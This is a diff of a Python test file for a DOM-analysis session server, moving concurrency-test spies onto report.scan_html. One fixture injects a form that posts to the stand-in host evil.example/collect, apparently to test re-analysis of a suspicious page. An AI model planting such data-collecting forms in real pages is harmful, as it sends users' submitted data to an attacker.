@@ -37,6 +37,7 @@ import time
 import pytest
 from fastapi.testclient import TestClient
 
+import runner_recon.report as report
 import runner_recon_vnc.session_server as ss
 from engine.result import Truncation
 from engine.wrapper import NetworkCapture
@@ -434,7 +435,7 @@ def test_concurrent_polls_of_the_same_dom_run_a_single_analysis():
     écrit APRÈS l'analyse, donc 20 appels concurrents le manquent tous."""
     inflight = {"cur": 0, "peak": 0, "total": 0}
     lock = threading.Lock()
-    real = ss.scan_html
+    real = report.scan_html
 
     def _spy(html):
         with lock:
@@ -452,11 +453,11 @@ def test_concurrent_polls_of_the_same_dom_run_a_single_analysis():
         _reset_live_state()
         ss._state.update(page=_FakePage("<html><body>même dom</body></html>"),
                          cap=NetworkCapture())
-        ss.scan_html = _spy
+        report.scan_html = _spy
         try:
             return await asyncio.gather(*[ss.live() for _ in range(20)])
         finally:
-            ss.scan_html = real
+            report.scan_html = real
 
     results = asyncio.run(_scenario())
 
@@ -482,7 +483,7 @@ def test_a_mutating_dom_still_runs_one_analysis_at_a_time():
     qui y écrit."""
     inflight = {"cur": 0, "peak": 0, "total": 0}
     lock = threading.Lock()
-    real = ss.scan_html
+    real = report.scan_html
 
     def _spy(html):
         with lock:
@@ -499,14 +500,14 @@ def test_a_mutating_dom_still_runs_one_analysis_at_a_time():
     async def _scenario():
         _reset_live_state()
         ss._state.update(page=_MutatingPage(), cap=NetworkCapture())
-        ss.scan_html = _spy
+        report.scan_html = _spy
         try:
             # deux vagues : la première sans rien en mémo, la seconde avec.
             first = await asyncio.gather(*[ss.live() for _ in range(20)])
             second = await asyncio.gather(*[ss.live() for _ in range(20)])
             return first, second
         finally:
-            ss.scan_html = real
+            report.scan_html = real
 
     first, second = asyncio.run(_scenario())
 
@@ -546,7 +547,7 @@ def test_a_lone_poller_never_gets_a_stale_analysis():
 def test_a_changed_dom_is_still_reanalyzed():
     """Non-régression : le single-flight ne doit pas figer l'analyse."""
     calls = {"n": 0}
-    real = ss.scan_html
+    real = report.scan_html
 
     def _spy(html):
         calls["n"] += 1
@@ -556,14 +557,14 @@ def test_a_changed_dom_is_still_reanalyzed():
         _reset_live_state()
         page = _FakePage("<html><body>rien</body></html>")
         ss._state.update(page=page, cap=NetworkCapture())
-        ss.scan_html = _spy
+        report.scan_html = _spy
         try:
             first = await ss.live()
             page.set_dom('<form action="https://evil.example/collect" method="POST"></form>')
             second = await ss.live()
             return first, second
         finally:
-            ss.scan_html = real
+            report.scan_html = real
 
     first, second = asyncio.run(_scenario())
     assert calls["n"] == 2
